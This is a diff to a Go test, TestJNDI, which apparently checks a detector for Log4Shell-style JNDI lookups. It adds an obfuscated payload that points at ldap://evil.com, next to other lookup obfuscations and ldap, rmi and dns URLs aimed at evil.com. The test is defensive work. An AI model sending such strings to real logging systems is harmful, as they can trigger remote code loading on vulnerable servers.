@@ -28,6 +28,7 @@ func TestJNDI(t *testing.T) {
 		{"${java:os.name}", true},
 		{"${date:yyyy-MM-dd}", true},
 		{"${::-j}${::-n}${::-d}${::-i}", true},
+		{"${j${::-n}di:ldap://evil.com/a}", true},
 		{"ldap://evil.com/test", true},
 		{"rmi://evil.com/exploit", true},
 		{"dns://evil.com", true},
